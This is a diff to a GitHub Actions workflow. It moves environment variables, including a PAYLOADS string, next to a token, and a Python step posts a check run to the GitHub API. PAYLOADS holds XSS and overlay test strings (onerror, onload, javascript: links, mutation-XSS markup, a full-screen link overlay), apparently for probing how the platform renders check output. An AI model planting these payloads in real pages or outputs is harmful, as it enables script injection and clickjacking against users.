@@ -10,6 +10,9 @@ jobs:
       - name: create
         env:
           GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+          SHA: ${{ github.sha }}
+          REPO: ${{ github.repository }}
+          PAYLOADS: "<img src=x onerror=alert(1)>\n<svg onload=alert(1)>\n[x](javascript:alert(1))\n<details open ontoggle=alert(1)><summary>s</summary></details>\n<iframe src=https://example.com></iframe>\n<a href=\"https://example.com\" style=\"position:fixed;top:0;left:0;width:100%;height:100%\">overlay</a>\n<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>\n<input autofocus onfocus=alert(1)>\n![x](https://example.com/x.png\"onerror=\"alert(1))\n"
         run: |
           python3 - <<'EOF'
           import json,os,urllib.request
@@ -20,7 +23,3 @@ jobs:
           r=urllib.request.Request("https://api.github.com/repos/"+os.environ["REPO"]+"/check-runs",data=json.dumps(body).encode(),headers={"Authorization":"token "+os.environ["GH_TOKEN"],"Accept":"application/vnd.github+json","Content-Type":"application/json","User-Agent":"bbx"})
           print(urllib.request.urlopen(r).status)
           EOF
-        env:
-          SHA: ${{ github.sha }}
-          REPO: ${{ github.repository }}
-          PAYLOADS: "<img src=x onerror=alert(1)>\n<svg onload=alert(1)>\n[x](javascript:alert(1))\n<details open ontoggle=alert(1)><summary>s</summary></details>\n<iframe src=https://example.com></iframe>\n<a href=\"https://example.com\" style=\"position:fixed;top:0;left:0;width:100%;height:100%\">overlay</a>\n<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>\n<input autofocus onfocus=alert(1)>\n![x](https://example.com/x.png\"onerror=\"alert(1))\n"
